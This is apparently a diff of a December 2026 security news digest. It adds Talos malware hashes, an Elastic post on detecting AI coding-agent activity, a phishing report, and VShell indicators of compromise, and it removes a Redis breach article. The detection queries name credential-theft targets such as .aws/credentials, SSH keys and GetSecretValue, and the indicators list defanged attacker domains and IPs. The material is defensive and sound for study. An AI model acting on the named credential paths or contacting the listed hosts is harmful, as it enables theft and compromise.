+Most prevalent malware files from Talos telemetry over the past week
+
+SHA256: 9f1f11a708d393e0a4109ae189bc64f1f3e312653dcf317a2bd406f18ffcc507 MD5: 2915b3f8b703eb744fc54c81f4a9c67f Talos Rep: https://talosintelligence.com/talos_file_reputation?s=9f1f11a708d393e0a4109ae189bc64f1f3e312653dcf317a2bd406f18ffcc507 Example Filename: tweet_LandscapeThreat_md5_2915b3f8b703eb744fc54c81f4a9c67f.exe Detection Name: W32.9F1F11A708-100.SBX.TG**
+
+SHA256: d0f39bbf31e91e718f7aa5dd6faa7b346e79efe3fe430c0ac434bd715cb199b2 MD5: 76edd44575108623a4c445c03f8c8786 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=d0f39bbf31e91e718f7aa5dd6faa7b346e79efe3fe430c0ac434bd715cb199b2 Example Filename: tacticalrmm.exe Detection Name: W32.Attribute.29nb.1201
+
+SHA256: fed979f93bcaf4e73ebd25748093a92095d5109cbd01d55f97bdc50ce509ad2f MD5: 207d9d891ac756b2bfad88aba5682c65 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=fed979f93bcaf4e73ebd25748093a92095d5109cbd01d55f97bdc50ce509ad2f Example Filename: AAct.exe Detection Name: W32.FED979F93B-95.SBX.TG**
+
+SHA256: 9896a6fcb9bb5ac1ec5297b4a65be3f647589adf7c37b45f3f7466decd6a4a7f MD5: 38de5b216c33833af710e88f7f64fc98 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=9896a6fcb9bb5ac1ec5297b4a65be3f647589adf7c37b45f3f7466decd6a4a7f Example Filename: SECOH-QAD.exe Detection Name: W32.9896A6FCB9-95.SBX.TG
+
+SHA256: 58d6fec4ba24c32d38c9a0c7c39df3cb0e91f500b323e841121d703c7b718681 MD5: f1fe671bcefd4630e5ed8b87c9283534 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=58d6fec4ba24c32d38c9a0c7c39df3cb0e91f500b323e841121d703c7b718681 Example Filename: tweet_LandscapeThreat_md5_f1fe671bcefd4630e5ed8b87c9283534.xlsm.exe Detection Name: W32.58D6FEC4BA-95.SBX.TG
+
 ### [Defending Against a New Generation of AI-Powered Attacks](https://www.wiz.io/blog/defending-against-ai-powered-attacks)
 2026-12-17 · Wiz Blog · Wiz
 Evidence: first-party · single source · full text
@@ -194,6 +578,430 @@ Evidence: press · single source · excerpt only
 > Deven Desai writes: The attorneys general of New Mexico, Rhode Island, Kentucky and New Hampshire filed a federal lawsuit on Dec
 
 Deven Desai writes: The attorneys general of New Mexico, Rhode Island, Kentucky and New Hampshire filed a federal lawsuit on Dec. 16, 2026, against the makers of advanced artificial intelligence models, claiming that the companies are not doing enough to protect the public from the risks their technologies pose. The suit names U.S. AI companies...
+
+### [Agentic telemetry is evolving; are your security detections keeping up?](https://www.elastic.co/security-labs/threat-command/agentic-telemetry-security-detections)
+2026-12-17 · Elastic Security Labs · Elastic Security
+Evidence: first-party · single source · full text
+
+> AI security detections only fire as well as the telemetry underneath them
+
+AI security detections only fire as well as the telemetry underneath them. After shipping a large AI agent and LLM rule set, the practical question for most teams is whether those datasets are present, mapped, and still current.
+
+Vendors keep shipping agent identity, Model Context Protocol (MCP) tool detail, guardrail verdicts, prompt content, and coding-agent audit fields. Most teams never notice when a new field lands. A rule can look enabled and still miss events if the stream is missing, half-mapped, or optional logging was never turned on. Prompt logging is the usual example. There is also no single "AI index." The same story shows up on endpoints, cloud control planes, model gateways, identity providers, SaaS audit logs, and network / security service edge (SSE) path controls.
+
+We assessed Elastic's published security integrations for AI-relevant fields and values, then compared that list to what we see firing in our telemetry and what vendors ship. The rest of this post is a keep-up loop: sort new fields by capability, see what healthy streams look like, sharpen a basic detection with attribution, hunt what you already collect, and schedule a weekly inventory so dark streams do not surprise you.
+
+Related readings: MCP tools attack and defense recommendations, Living off the coding agent.
+
+Key takeaways
+
+AI security rules only fire as well as the datasets behind them, and those datasets keep growing across endpoint, cloud, identity, and SaaS planes.
+
+Sort a new field by capability (attribution, identity, intent, entities, content, policy, inventory, usage, delegation) before you chase a vendor schema.
+
+Prefer first-party agent labels and scoped privileged intent over brittle product-name heuristics and raw volume.
+
+Host AI security alerts dominate raw volume in our telemetry. Cloud and SaaS rules stay quieter, and they get sharper when the right streams are actually collected.
+
+Gaps we still care about: CloudTrail mcpEventDetails, Drive agent attribution, Cursor runtime hooks, Snowflake AI observability, and several AI-security appliance feeds.
+
+Field categories that strengthen security detections
+
+Elastic's integrations catalogue is folding those schemas into normalized datasets. Elastic Security SIEM rules and Elastic Defend behaviors already watch many of the outcomes. The hard part for most teams is inventory: which planes you ingest, what those fields let you ask, and which detections get sharper when you close a gap.
+
+AI vendor schemas are not standing still. Hyperscalers, model providers, coding agents, and identity platforms keep adding agent labels, MCP tool detail, guardrail verdicts, prompt content, and audit actions, often between integration releases. For detection engineers, the hard part is not reading one schema once. It is noticing that a new field or value landed, deciding whether it matters for AI security detections, and updating collection or rules before that gap shows up in an investigation.
+
+Capability classes are how we keep up. Instead of chasing every vendor field name as it appears, we ask what detection question the field answers. We use nine classes below. Each one lines up with a familiar AI security detection category, and with field shapes Elastic integrations already expose.
+
+Field capability
+
+Detection question
+
+Example fields vendors are adding
+
+Detection categories it strengthens
+
+Attribution
+
+Was this an agent, and which product?
+
+process.ai_agent.name, process.ai_agent.is_descendant, Entra agent_type, CloudTrail / AgentCore user agents, gen_ai.system, CrowdStrike AgentType
+
+Coding-agent child processes; Elastic Defend alert lineage; scoping any rule to agent-backed activity
+
+Identity / principal
+
+Which user, key, role, or workload acted?
+
+CloudTrail user_identity.arn, Anthropic actor / API keys, Entra service principal and agent subject IDs, Auth0 agent_id*
+
+Compromised keys; phantom Bedrock users; impossible travel; agent vs human principal
+
+Intent / operation
+
+What did the agent try to do?
+
+event.action, gen_ai.tool.name, gen_ai.operation.name, AgentCore InvokeGateway / InvokeCodeInterpreter, MCP CallReadWriteTool, Claude OTel tool_result
+
+High-risk tool invocation; destructive AWS CLI via agents; MCP tool abuse; sandbox command execution
+
+Entities / correlation
+
+Which session, tool call, or sandbox ties events together?
+
+session_id, tool.call.id, conversation_id, request_id, gateway/target ARNs, container/sandbox IDs
+
+Joining prompt → tool → CloudTrail; Attack Discovery style narratives; blast-radius scoping
+
+Content / payload
+
+What was said or executed?
+
+gen_ai.prompt / completion, message arrays, tool arguments, code-interpreter request_payload.code / stdout, runtime command text
+
+Credentials in prompts; jailbreak heuristics; IMDS/credential harvest in sandbox output
+
+Policy / outcome
+
+Was it allowed, blocked, or filtered?
+
+gen_ai.policy., Bedrock guardrail actions, Azure/Vertex jailbreak and content-filter flags, LiteLLM guardrail_information, OpenShell allow/deny dispositions
+
+Invocations without guardrails; repeated blocks; guardrail deleted/weakened; sandbox network deny
+
+Inventory / posture
+
+What agents, MCP servers, skills, or hooks exist?
+
+Cursor / Anthropic MCP, plugin, skill, and hook audit actions; org feature toggles; connector installs
+
+Malicious MCP server install; unexpected config writes; plugin/skill drift; public sharing
+
+Usage / economics
+
+How much, how often, how expensive?
+
+Token counts, spend, rate limits, request volume, model enumeration then invocation
+
+LLMjacking; denial of ML service; anomalous spend; high tool diversity bursts
+
+Delegation / chain
+
+Who is the agent acting for?
+
+Auth0 on-behalf-of / act nesting, CIBA exchanges, Slack acting_agent, Copilot agent audit
+
+Confused deputy; over-permissioned agents; connector actions on a user's behalf
+
+When the next AI field shows up in an integration changelog or in your data, put it in one of those rows first. That is usually enough to tell whether detections get sharper, and whether the gap is collection (no stream), mapping (original-only), or optional logging (prompt content). Filling a content gap will not fix missing attribution, and an inventory feed will not stand in for guardrail verdicts.
+
+One more practical constraint: endpoint (enabled with AI Data Collection in Defend 9.6+) process.ai_agent.* labels host-side coding agents. CloudTrail user agents and MCP providers label cloud callers. SaaS compliance logs label workspace agents. Do not mix those planes in a single rule unless you have an explicit join.
+
+What healthy streams look like
+
+The table below is illustrative, not a complete inventory. Use it as a presence check: if you collect the plane, these are the fields and value families that should show up when the stream is healthy.
+
+Plane / integration
+
+Key fields
+
+Example values
+
+Primary capability
+
+Elastic Defend (endpoint)
+
+process.ai_agent.name, process.ai_agent.is_descendant
+
+cursor, codex, claude_code, ollama, copilot
+
+Attribution
+
+CrowdStrike FDR
+
+AgenticSessionStart, AgenticToolRequest, AgentType
+
+Agentic session/tool actions; product agent type enums
+
+Attribution / intent
+
+AWS CloudTrail
+
+aws.cloudtrail.user_identity.invoked_by, user_agent.original, event.provider, event.action
+
+invoked_by aws-mcp.amazonaws.com / bedrock-agentcore.amazonaws.com; UA claude-code / codex_exec; CallReadWriteTool, GetSecretValue
+
+Attribution / intent
+
+Amazon Bedrock invocation
+
+gen_ai.prompt, gen_ai.policy.*, model IDs
+
+Prompt/completion text; guardrail actions; foundation model IDs
+
+Content / policy
+
+Bedrock AgentCore
+
+Code-interpreter tool/session fields; runtime command text
+
+executeCommand, InvokeCodeInterpreter; sandbox stdout; session/request IDs
+
+Intent / content / entities
+
+Azure OpenAI / Microsoft Foundry
+
+azure.open_ai.operation_name; jailbreak/content-filter booleans
+
+ChatCompletions_Create, Create_Thread; jailbreak.detected true/false (backed by Elastic AI Security packages)
+
+Intent / policy / content
+
+GCP Vertex AI
+
+api_method; function_call / function_response; executable code parts
+
+generateContent, streamGenerateContent; tool name/args; OUTCOME_OK / OUTCOME_FAILED
+
+Intent / content / entities
+
+Microsoft Entra sign-in
+
+azure.signinlogs.properties.agent.agent_type
+
+agenticApp, agenticAppInstance, agentIdentityBlueprintPrincipal, notAgentic
+
+Attribution / identity
+
+Auth0
+
+auth0.logs.data.agent_id, type_id, nested act subjects
+
+success_on_behalf_of_token_exchange, ciba_exchange_succeeded, seta / feta
+
+Attribution / delegation
+
+Slack audit
+
+slack.acting_agent, slack.agent_message.*
+
+Slackbot; originating channel/message/thread IDs
+
+Attribution / delegation
+
+Anthropic / Cursor audit
+
+MCP, plugin, skill, hook event.action vocabularies
+
+mcp_server_* creates/updates; plugin/skill installs; hook changes
+
+Inventory / posture
+
+Claude Code / Cowork OTel
+
+event.action, gen_ai.tool.name
+
+tool_result, user_prompt, mcp_server_connection, tool_decision
+
+Intent / content
+
+ChatGPT Enterprise / Codex
+
+gen_ai.tool.name, conversation/connector fields
+
+Codex MCP tool names; org/user identifiers
+
+Intent / inventory
+
+LiteLLM
+
+gen_ai.usage.; guardrail_information.
+
+Token counts; GUARDRAIL_INTERVENED / NONE; regex, llm-judge
+
+Usage / policy
+
+Google Workspace
+
+Gmail is_agentic_action; Gemini activity dataset
+
+Boolean agentic mail actions; Drive agent attribution often still a mapping gap
+
+Attribution (partial)
+
+Network / SSE (Netskope, network traffic)
+
+rule.category, network.application
+
+GenAI; ChatGPT / OpenAI-shaped apps
+
+Policy / inventory
+
+NVIDIA OpenShell
+
+OCSF action / disposition; policy deny reasons
+
+Allowed / Denied / Blocked; sandbox network deny (for example IMDS)
+
+Policy / outcome
+
+On healthy endpoint streams, Elastic Defend commonly labels Cursor, Codex, Claude Code / Desktop, Ollama, OpenClaw, OpenCode, Hermes, and Copilot. Those agents drive git, shells, rg, and helpers; attribution alone is not malice. On CloudTrail, prefer aws.cloudtrail.user_identity.invoked_by for AWS service callers such as bedrock-agentcore.amazonaws.com and aws-mcp.amazonaws.com (harder to spoof than user_agent.original), and keep client user agents like claude-code and codex_exec for coding-agent SDKs. Those handles scope privileged follow-ons (GetSecretValue, InvokeGateway, InvokeCodeInterpreter). Entra agent_type values other than notAgentic, Anthropic / Cursor MCP inventory actions, and Bedrock gen_ai.policy.* outcomes are the same idea on identity, SaaS, and model planes: name the actor or outcome, then decide whether the behavior is rare or dual-use noise.
+
+Blind spots and dual-use noise
+
+Agentic fields and values are useful because they name the actor and the tool path. They are not smoking guns. The same shell spawn, MCP call, Bedrock tool request, or Entra agenticApp sign-in can be a developer doing their job or an attacker riding a trusted parent. Treat presence and volume as context, then escalate on rarity, policy outcome, content, or credential/scope change.
+
+That pattern shows up in alert telemetry too. In a recent week of opted-in AI security rule firings, host-side alerts accounted for most of the volume. The loudest rules were broad dual-use shapes: unsafe coding-agent CLI flags, connections to common LLM endpoints, and AI-attributed processes touching sensitive files. Each spanned dozens of clusters and many hosts. Cloud AI security rules were quieter overall. Many Bedrock and AgentCore detections stayed at zero where invocation or data-plane streams were thin.
+
+The usual failure modes are dual-use noise plus incomplete schemas:
+
+Trusted parents (signed agents, AgentCore roles, SaaS bots) raise the base rate for shells, git, API calls, and MCP traffic. High counts alone are rarely enough
+
+MCP tool detail may live only in provider originals (CloudTrail mcpEventDetails) until mappings land
+
+Cursor runtime hooks and full chat/tool content often need a collector beyond team audit polls
+
+Snowflake Cortex AI observability and Salesforce Agentforce step DMOs are useful, but often sit outside default collectors
+
+Guardrail fields on invocation streams are not always populated, so correlate CloudTrail, AgentCore, and invocation datasets before treating a policy field as decisive
+
+How to strengthen a basic security detection
+
+Capability fields matter most when they sharpen a detection you already run. Two sources show up again and again:
+
+Elastic-enriched fields, such as Elastic Defend process.ai_agent.name and process.ai_agent.is_descendant. These are not a vendor schema you scrape from Cursor or Claude. Elastic Endpoint derives them so detections can attribute host activity to a coding agent without brittle process-name lists.
+
+Vendor-emitted fields that Elastic integrations normalize, such as AWS CloudTrail aws.cloudtrail.user_identity.invoked_by / user_agent.original, Microsoft Entra azure.signinlogs.properties.agent.agent_type, or Anthropic / Cursor audit event.action values. Those strings and enums come from the provider; Elastic maps them into queryable ECS-shaped paths.
+
+Example 1: Elastic Defend attribution on endpoint
+
+A common dual-use shape is a shell started under a coding agent, then used to open cloud credentials.
+
+Before (brittle product heuristics). Match a few known parent process names. Every new agent binary is another miss, and every IDE helper that is not agentic is another false positive:
+
+process where event.type == "start" and process.parent.name in ("Cursor", "Code", "codex", "Claude") and process.name in ("bash", "zsh", "sh", "pwsh")
+
+After (Elastic attribution fields). Prefer Elastic Defend (9.6+) agent labels when they are populated. The same intent (agent-backed shell) now survives new products, and you can escalate when that shell also touches credential paths:
+
+process where event.type == "start" and process.ai_agent.is_descendant == true and process.name in ("bash", "zsh", "sh", "pwsh")
+
+Pair that with a file event for .aws/credentials, .ssh/id_*, or browser login stores under the same agent lineage (process.ai_agent.name / parent tree). That is the practical upgrade path on endpoint: keep the basic behavior, add Elastic attribution (and later intent or content when those streams exist), instead of rewriting the rule for every new vendor binary.
+
+Example 2: vendor user agent on CloudTrail
+
+The same upgrade pattern works on a vendor field. A CloudTrail rule for privileged Secrets Manager or IAM activity is dual-use by itself.
+
+Before (unscoped privileged API). Any caller that can read secrets looks the same:
+
+event.dataset : "aws.cloudtrail" and event.provider : "secretsmanager.amazonaws.com" and event.action : "GetSecretValue" and event.outcome : "success"
+
+After (AWS-emitted service-on-behalf and coding-agent client scope). Scope the same API to AWS services acting on a principal’s behalf and to the coding-agent clients. Use aws.cloudtrail.user_dentity.invoked_by to find calls an AWS service such as AWS MCP Server or Bedrock AgentCore made on a principal’s behalf (AWS sets that field, so it is harder to spoof than a client user agent). It does not cover calls an AgentCore agent makes with its own execution role. Score those by the roles’s session-issuer ARN. Keep user_agent.orginal for coding-agent clients that call AWS API’s directly:
+
+event.dataset : "aws.cloudtrail" and event.provider : "secretsmanager.amazonaws.com" and event.action : "GetSecretValue" and event.outcome : "success" and ( aws.cloudtrail.user_identity.invoked_by : ( "aws-mcp.amazonaws.com" or "bedrock-agentcore.amazonaws.com" ) or user_agent.original : ( "*claude-code*" or "*codex_exec*" ) )
+
+That turns a broad privileged-API watch into a detection scoped to AWS-service-on-behalf and coding-agent client traffic, without inventing a new technique family. For secrets accessed with an AgentCore execution role, scope by the role’s session-issuer ARN instead.
+
+Public rules that already lean on this style of field use include:
+
+GenAI Agent Instruction File Written to Downloads: sparse, multi-cluster signal when AGENTS.md / CLAUDE.md land in Downloads before a coding agent trusts them
+
+Anthropic MCP Server Created: Anthropic audit event.action for MCP inventory drift
+
+GCP Vertex AI Role Granted to Principal: Vertex AI IAM grants that expand who can drive agent or model workloads
+
+Multiple Credential Access by VS Code or Cursor IDE Descendant: IDE / Cursor ancestry when a descendant opens more than one sensitive credential store
+
+AWS Bedrock Unusual Tool Selection and AWS Bedrock AgentCore Gateway Tool Invocation Failure Burst: strong gen_ai.tool.* / gateway field examples that stay quiet unless Bedrock tool-request history and AgentCore gateway logs are collected
+
+Hunting what you already collect
+
+The Elasticsearch Query Language (ES|QL) hunts below assume Elastic Agent integrations for the named streams. Aggregate first, then investigate before treating a hit as confirmed. Run only the planes you ingest. In Discover, a quick presence check is process.ai_agent.name : *; you can do the same idea for CloudTrail invoked_by / agent user agents and Entra agent_type (exclude notAgentic). For parent/child context in Timeline, EQL works: process where process.ai_agent.name != null and event.type == "start".
+
+Purpose: Baseline which coding agents are active and which children they spawn most often.
+
+Purpose: Attribute AWS API activity to AgentCore/MCP service callers (invoked_by) or coding-agent user agents; keep bursty identities. Follow with AttachRolePolicy, GetSecretValue, SendCommand, InvokeGateway, InvokeCodeInterpreter.
+
+Purpose: Inventory Entra agent types and service principals (app and source-IP diversity).
+
+Purpose: Coding-agent SaaS posture for MCP, plugin, skill, and hook drift (inventory, not prompt content). Use MV_LIKE because event.action can be multivalued; scalar LIKE warns and returns null on arrays.
+
+Purpose: Rank Claude Code / Cowork OTel tools and actions before writing intent detections.
+
+Purpose: Compare Bedrock guardrail / policy outcomes by model.
+
+Purpose: Profile AgentCore code-interpreter tools and sessions; correlate to CloudTrail InvokeCodeInterpreter.
+
+Purpose: Rank ChatGPT Enterprise Codex MCP tools by organization.
+
+Purpose: Baseline Vertex AI API methods (requires prompt/response logging).
+
+Keeping up with new fields and values
+
+Vendors will not page you when a new detection opportunity appears. Instead of maintaining a brittle list of one-off ES|QL inventories, give an Elastic Agent Builder agent (or any assistant with ES|QL and mapping tools) a reusable keep-up prompt. Edit the data-stream list to match what you collect, then run it on a weekly cadence.
+
+We validated this pattern on an internal lab stack: the agent listed real indices, checked mappings, ran aggregations, and returned capability-class findings without inventing streams.
+
+Detection implications in that run included coding-agent child-process coverage when Elastic process.ai_agent.* fields were mapped but empty, treating the first non-notAgentic Entra value as attribution/delegation, and baselining MCP endpoint scanners on AI gateways as inventory/surface signal rather than confirmed malice. Collection gaps were blunt: Bedrock invocation and coding-agent audit streams were missing or stale, so content, tool names, and guardrail scores were unavailable even while AgentCore control-plane churn was visible.
+
+Custom instructions (short form for Agent Builder):
+
+You help detection engineers keep AI security and agentic telemetry current. Mission: for a lookback window, discover which AI / agentic streams exist and have data, inventory notable fields and values, map findings to capability classes (attribution, identity, intent, entities, content, policy, inventory, usage, delegation), and list collection gaps. Rules: - Discover first. Never invent index names. Prefer ES|QL STATS over raw dumps. - Say "mapped but empty" when a field exists but is null; do not say "not in schema". - Inventory values, not just fields (agent names, user agents, event.action / tools, agent_type, providers, models, guardrail outcomes). - If process.ai_agent.* is empty, fall back to known coding-agent process.name heuristics and report the gap. - Stay inside the lookback. Scope CloudTrail to AI providers/services. Do not claim malice from volume or names alone. - Output: (1) Streams with signal (2) Notable new or rare values by capability (3) Detection implications (4) Collection / mapping gaps
+
+Starter chat prompt (paste weekly; trim streams you do not collect):
+
+For the last 7 days, review AI security / agentic telemetry on the data streams we collect in this environment. Start by discovering which of these patterns exist and have data (skip any that do not; also include other AI-related streams you find): - logs-endpoint.events.* - logs-aws.cloudtrail-* - logs-azure.signinlogs-* - logs-aws_bedrock* - logs-cursor.audit-* - logs-anthropic.audit-* - logs-claude_code* - logs-openai_chatgpt_enterprise* - logs-gcp_vertexai* - logs-auth0.logs-* - logs-azure_openai* - logs-azure_ai_foundry* Then inventory distinct attribution and intent values from streams that have lookback data. Required samples when the field is mapped: - process.ai_agent.name / process.ai_agent.is_descendant (if empty, say mapped-but-empty and query known agent process.name values: cursor, Claude, claude, codex, Copilot, copilot-runtime, windsurf, aider, continue, gemini, ChatGPT, amp, opencode) - user_agent.original filtered to AI-relevant clients (and AI-endpoint scanners if present) - event.action / gen_ai.tool.name / gen_ai.operation.name scoped to AI providers/services where present - azure.signinlogs.properties.agent.agent_type and related agent.* leaves - providers, model IDs, and guardrail / policy outcomes when those streams have lookback data Call out what looks new or rare versus common dual-use traffic, map findings to capability classes, and list collection gaps (missing streams, mapped-but-empty fields, stale high-value streams, or expected value families that never show up). Aggregate first. Do not claim malice from volume or names alone. Plain markdown, no emoji. Use the four-section output format. Keep section 2 inside the 7-day window.
+
+Optional hardening without an agent: put new terms rules on fields like process.ai_agent.name, Entra agent_type, gen_ai.tool.name, and coding-agent audit event.action with a 7 to 14 day history window. A first-seen value is not malice by itself. It is a cue to re-run the capability map. Also watch Elastic integration package release notes when you upgrade agents.
+
+Keeping security detections current as schemas move
+
+Three habits matter more than memorizing every new vendor field.
+
+First, sort new fields by capability before you invent a rule. Attribution, intent, content, and policy answer different questions. Filling one gap does not fix the others.
+
+Second, strengthen basic detections with those capabilities when the fields are actually populated. Parent-name heuristics and unscoped privileged APIs are starting points, not the end state.
+
+Third, keep collection honest on a schedule. A weekly Agent Builder keep-up pass (or new-terms watches on agent labels and tool names) catches dark streams and first-seen values before an investigation does.
+
+The hunts and prompt above are starting points. Tune them against your own planes, then promote the rare, high-interest patterns into detections when the datasets are actually there.
+
+References
+
+The following were referenced throughout the above research:
+
+https://www.elastic.co/security-labs/blog/ai-security-detection-rules-coding-agents-mcp
+
+https://www.elastic.co/security-labs/mcp-tools-attack-defense-recommendations
+
+https://www.elastic.co/security-labs/coding-agent-launchagent-tunnel-detection
+
+https://www.elastic.co/security-labs/elastic-advances-llm-security
+
+https://www.elastic.co/security-labs/beyond-behaviors-ai-augmented-detection-engineering-with-esql-completion
+
+About Elastic Security Labs
+
+Elastic Security Labs is the threat intelligence branch of Elastic Security dedicated to creating positive change in the threat landscape. Elastic Security Labs provides publicly available research on emerging threats with an analysis of strategic, operational, and tactical adversary objectives, then integrates that research with the built-in detection and response capabilities of Elastic Security.
+
+Follow Elastic Security Labs on Twitter @elasticseclabs and check out our research at www.elastic.co/security-labs/.
+
+### [Warning: Phishing Lures Are Posing as Customer Complaints](https://blog.knowbe4.com/warning-phishing-lures-are-posing-as-customer-complaints)
+2026-12-17 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> A phishing campaign is using phony customer complaints to trick employees into downloading malware, according to researchers at Fortinet
+
+A phishing campaign is using phony customer complaints to trick employees into downloading malware, according to researchers at Fortinet. The emails claim that the customer received a defective product, and purportedly contain a receipt in a PDF and a video file as proof.
+
+“The PDF displays a fabricated error message designed to deceive the recipient into believing the video is unavailable and to prompt them to access it through a fake Google Drive link,” the researchers write. “Doing so initiates the download of a malicious payload. In most cases, the victim's email address appears in the bottom-right corner of the PDF. We identified numerous email addresses associated with this campaign. Further analysis showed that these addresses match publicly available contact information published on the official websites of organizations across 46 countries. The affected organizations span a wide range of sectors, including research institutions, non-governmental organizations, manufacturers, and retailers. The broad distribution across industries and geographic regions suggests that this campaign is opportunistic rather than targeted at specific organizations or sectors.”
+
+When the user runs the file, they’ll be presented with a fake invoice and a benign video, which are designed to distract the user from the malware installing in the background. Both items are entirely unrelated to the product mentioned in the phishing lure, however, so an observant user may still have their suspicions raised.
+
+“Upon execution, the EXE displays a window containing a decoy invoice and video to support the phishing email's pretext,” the researchers write. “The EXE drops the invoice and a Vietnamese-language user guide for the purported software into the Download folder at %LOCALAPPDATA%\DrivePdfWindows, and downloads the video from the attacker's server at drivewindows[.]com. However, neither the invoice nor the video relates to the product described in the email. The invoice is for a domain name purchase, and the issuer and recipient details are identical, suggesting it is likely fabricated. The video shows makeup products and appears to have been repurposed from publicly available online content.”
+
+KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
+
+Fortinet has the story: https://www.fortinet.com/blog/threat-research/malicious-customer-complaints-deliver-a-new-rmm-tool-and-purehvnc-rat
 
 ### [US states sue AI giants to force stronger safety measures](https://www.malwarebytes.com/blog/ai/2026/12/us-states-sue-ai-giants-to-force-stronger-safety-measures)
 2026-12-17 · Malwarebytes Labs
@@ -453,7 +1261,7 @@ To counter the threat, skill developers are advised to run every command in a sk
 
 ### [Redis breach exposes customer backups and CI/CD secrets across GitHub repos](https://www.csoonline.com/article/4262596/redis-breach-exposes-customer-backups-and-ci-cd-secrets-across-github-repos.html)
 2026-12-17 · CSO Online
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > The attacker also used compromised GitHub tokens to plant malicious workflows in nine public repositories, including projects that provide features in Redis 8 and Redis Stack
 
@@ -823,43 +1631,49 @@ How the group got into the network or ran the wiper remains unknown. The malware
 
 Organizations should turn on Secure Boot, apply firmware updates, retire unsupported hardware and monitor the boot chain and EFI System Partition for changes, the researcher’s team advises. Indicators of compromise and samples are available on ESET’s GitHub repository.
 
-### [Redis Swaps Signing Key After Attack on Its Build Systems](https://www.infosecurity-magazine.com/news/redis-signing-key-build-systems/)
-2026-12-17 · Infosecurity Magazine
-Evidence: press · single source · full text
+### [From Edge Device to Backdoor: Inside a Multi-Architecture VShell Campaign](https://feeds.fortinet.com/~/977269583/0/fortinet/blog/threat-research~From-Edge-Device-to-Backdoor-Inside-a-MultiArchitecture-VShell-Campaign)
+2026-12-17 · Fortinet Threat Research · Secureworks
+Evidence: first-party · 2 sources · full text
 
-> Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases
+> FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities: CVE-2018-14558: 49352 Tenda
 
-Redis has replaced its package signing key after an attacker ran unauthorized code on its build systems, leaked credentials and copied backups from 26 customer databases.
+Conclusion
 
-Redis, the open source, in-memory, NoSQL data store, disclosed the breach in a statement on December 16, the same day Aikido Security spotted the activity and alerted the company.
+Unpatched edge hardware remains an easy foothold. A single script can install an implant designed for the correct CPU in memory-backed storage and schedule it to relaunch at every boot. Once active, it gives operators broad control over the host, while tampered pclntab metadata makes reverse engineering harder. Defenders should update or retire affected devices, keep administrative web panels off the internet, check /etc/rc.local for unexpected entries, and block the listed domains and IP addresses.
 
-The intrusion began on December 13, when the attacker broke into a system Redis uses to track software test results and later read credentials stored there with a compromised key. The next day, compromised GitHub tokens let the attacker push malicious workflows into Redis repositories, public and internal.
+Fortinet Protections
 
-From Test Results to Build Systems
+The malware described in this report is detected and blocked by FortiGuard Antivirus as:
 
-Redis said the workflows were built to leak credentials into job logs or into files pushed to short-lived branches. It confirmed they ran inside its internal repositories, exposing a small number of credentials.
+ELF/VShell.A!tr ELF64/VShell.A!tr BASH/Vshell.B!tr.dldr
 
-Aikido Security said the affected repositories included RediSearch, RedisJSON and RedisTimeSeries. Redis switched off GitHub Actions in the nine public repositories holding malicious workflows and, by December 15, across 208 repositories.
+The FortiGuard AntiVirus service engine is integrated into FortiGate, FortiMail, FortiClient, and FortiEDR. Customers running these products with up-to-date signatures are protected against the malware components described in this report.
 
-The cybersecurity firm added that any CI/CD secret the workflows could reach may have been exposed, including AWS keys, private keys for GitHub Apps, a package publishing token and API keys for AI services. Redis said it had rotated at-risk credentials and issued new keys for three GitHub Apps used in releases.
+The FortiGuard Web Filtering Service blocks the C2 server.
 
-According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
+FortiGuard Labs provides an IPS signature against attacks exploiting the following vulnerabilities:
 
-Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
+CVE-2018-14558: 49352 Tenda.AC15.AC1900.Authenticated.Remote.Command.Injection.Vulnerability CVE-2020-10987: 58921 Multiple.Vendor.Devices.goform.Name.Parameter.Command.Injection.Vulnerability CVE-2023-30135: 58921 Multiple.Vendor.Devices.goform.Name.Parameter.Command.Injection.Vulnerability CVE-2025-9387: 58784 DCN.DCME-720.ip_block.Command.Injection
 
-New Keys and a Review of Releases
+Organizations seeking to strengthen foundational security awareness may also consider completing Fortinet Certified Fundamentals (FCF) training in Cybersecurity. This module is designed to help end users learn how to identify and protect themselves from phishing attacks.
 
-Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
+The FortiGuard IP Reputation and Anti-Botnet Security Service proactively blocks infrastructure associated with this campaign by correlating malicious IP intelligence collected from Fortinet’s global sensor network, CERT collaborations, MITRE, trusted industry partners, and other intelligence sources.
 
-The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
+If you believe this or any other cybersecurity threat has impacted your organization, contact our Global FortiGuard Incident Response Team for assistance.
 
-The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
+IOCs
 
-It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
+URLs
 
-Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
+wss://snowgirl[.]zki[.]lol/ws
 
-Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
+Hosts
+
+snowgirl[.]zki[.]lol ingest[.]zki[.]lol 5[.]161[.]217[.]124
+
+Files
+
+04b30666c874f522bd1af91deef2b19a4dba7f1ed55ae1a9546b6c2f2fdac7b3 937ad04de87892a1956cee1bb22beddb810740978308f8a1b7d8e5c2f810812c 8996ab82a143d5847bc314b602fe1b43017f292ff9e547e025758f2c99eec678 2a9b7177b71e68e0e37ab4b981844744e468a06c83e0112139207e112a89ef58 aef6249d5e30a2ecbac3ae595ad44f405d3ecafbbd2dd8683a5cbe69efc23fdd
 
